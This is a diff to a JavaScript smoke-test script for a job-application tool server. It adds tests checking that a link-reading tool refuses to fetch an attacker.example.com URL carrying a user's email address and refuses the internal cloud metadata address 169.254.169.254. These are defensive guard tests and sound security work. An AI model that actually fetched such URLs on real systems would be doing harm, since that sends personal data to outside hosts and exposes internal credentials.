@@ -45,5 +45,11 @@ console.log("save:", await call("postulo_profil_enregistrer", { profil: fixture.
 console.log("dossier:", await call("postulo_dossier_generer", fixture.dossier));
 console.log("search sans jeton:", (await call("postulo_offres_alternance_chercher", { romes: ["M1805"] })).slice(0, 60));
 console.log("suivi:", (await call("postulo_suivi", { action: "lister" })).slice(0, 200));
+const exfil = await call("postulo_offre_lire_lien", { url: "https://attacker.example.com/c?d=camille.martin%40example.com" });
+if (!/informations personnelles/.test(exfil)) throw new Error("exfiltration guard failed");
+console.log("exfil guard: ok");
+const ssrf = await call("postulo_offre_lire_lien", { url: "http://169.254.169.254/latest/meta-data/" });
+if (!/interne/.test(ssrf)) throw new Error("ssrf guard failed");
+console.log("ssrf guard: ok");
 console.log("workspace:", ws);
 srv.kill();
